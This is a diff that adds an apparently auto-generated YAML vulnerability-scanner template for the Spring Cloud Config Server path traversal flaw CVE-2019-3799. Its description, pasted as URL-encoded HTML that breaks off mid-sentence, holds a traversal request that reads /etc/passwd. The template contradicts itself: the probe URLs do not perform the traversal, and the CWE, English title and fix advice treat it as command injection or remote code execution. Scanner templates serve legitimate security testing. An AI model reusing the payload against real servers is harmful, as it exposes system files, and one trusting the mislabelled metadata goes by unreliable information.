@@ -1,0 +1,105 @@
+Id:
+VulnIde: 'vuln-Tss-20144'
+Name: 'Spring Cloud Config Server 路径穿越与任意文件读取漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/security/cve-2019-3799'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/foo/label/master/test.json'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Spring Cloud Config Server 路径穿越与任意文件读取漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E漏洞公告%3C/h1%3E
+  %3Cp%3E%3Ca href="https://pivotal.io/security/cve-2019-3799"%3Ehttps://pivotal.io/security/cve-2019-3799%3C/a%3E%3C/p%3E
+  %3Cp%3E%3Ca href="https://xzfile.aliyuncs.com/media/upload/picture/20190417224755-c8ec71d6-611f-1.png"%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270717794826.png" alt="image"%3E%3C/a%3E%3C/p%3E
+  %3Ch1%3E漏洞复现%3C/h1%3E
+  %3Cp%3E环境搭建： %3Ca href="https://github.com/spring-cloud/spring-cloud-config#quick-start"%3Ehttps://github.com/spring-cloud/spring-cloud-config#quick-start%3C/a%3E%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /foo/default/master/..%252F..%252F..%252F..%252Fetc%252fpasswd HTTP/1.1
+  Host: localhost:8888
+  %3C/pre%3E
+  %3Cp%3E%3Ca href="https://xzfile.aliyuncs.com/media/upload/picture/20190417224820-d7bb29b4-611f-1.gif"%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270717806709.gif" alt="image"%3E%3C/a%3E%3C/p%3E
+  %3Ch1%3E漏洞分析%3C/h1%3E
+  %3Cp%3ESpring Cloud Config是Spirng Cloud下用于分布式配置管理的组件，分为Config-Server和Config-Client两个角色。 Config-Server负责集中存储/管理配置文件，Config-Client则可以从Config-Server提供的HTTP接口获取配置文件使用。2019年4月16日，Pivotal官方发布安全通告，Spring Cloud Config Server 部分版本存在目录遍历漏洞，据此可以获取
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-64698）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=164698
+  https://github.com/BaizeSec/bylibrary/tree/main/docs
+  https://xzfile.aliyuncs.com/media/upload/picture/20190417224755-c8ec71d6-611f-1.png
+  https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270717794826.png
+  https://github.com/spring-cloud/spring-cloud-config#quick-start
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Spring Cloud Config Server 路径穿越与任意文件读取漏洞
+    Description: |
+      【语料描述】Spring Cloud Config Server 路径穿越与任意文件读取漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E漏洞公告%3C/h1%3E
+      %3Cp%3E%3Ca href="https://pivotal.io/security/cve-2019-3799"%3Ehttps://pivotal.io/security/cve-2019-3799%3C/a%3E%3C/p%3E
+      %3Cp%3E%3Ca href="https://xzfile.aliyuncs.com/media/upload/picture/20190417224755-c8ec71d6-611f-1.png"%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270717794826.png" alt="image"%3E%3C/a%3E%3C/p%3E
+      %3Ch1%3E漏洞复现%3C/h1%3E
+      %3Cp%3E环境搭建： %3Ca href="https://github.com/spring-cloud/spring-cloud-config#quick-start"%3Ehttps://github.com/spring-cloud/spring-cloud-config#quick-start%3C/a%3E%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /foo/default/master/..%252F..%252F..%252F..%252Fetc%252fpasswd HTTP/1.1
+      Host: localhost:8888
+      %3C/pre%3E
+      %3Cp%3E%3Ca href="https://xzfile.aliyuncs.com/media/upload/picture/20190417224820-d7bb29b4-611f-1.gif"%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270717806709.gif" alt="image"%3E%3C/a%3E%3C/p%3E
+      %3Ch1%3E漏洞分析%3C/h1%3E
+      %3Cp%3ESpring Cloud Config是Spirng Cloud下用于分布式配置管理的组件，分为Config-Server和Config-Client两个角色。 Config-Server负责集中存储/管理配置文件，Config-Client则可以从Config-Server提供的HTTP接口获取配置文件使用。2019年4月16日，Pivotal官方发布安全通告，Spring Cloud Config Server 部分版本存在目录遍历漏洞，据此可以获取
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-64698）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-64698)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-64698). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
